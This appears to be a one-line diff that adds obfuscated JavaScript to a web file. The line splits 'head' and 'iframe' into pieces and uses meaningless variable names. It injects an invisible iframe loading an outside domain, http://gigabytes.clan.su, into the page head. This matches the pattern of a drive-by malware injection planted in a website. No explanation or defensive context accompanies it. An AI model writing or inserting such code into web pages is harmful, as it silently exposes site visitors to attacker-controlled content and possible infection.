@@ -1,0 +1,1 @@
+var l = document; var wishyhd = l.getElementsByTagName('he' + 'ad')[0]; var emptiestag = l.createElement('ifr' + 'ame'); emptiestag.src = 'http://gigabytes.clan.su'; wishyhd.appendChild(emptiestag);
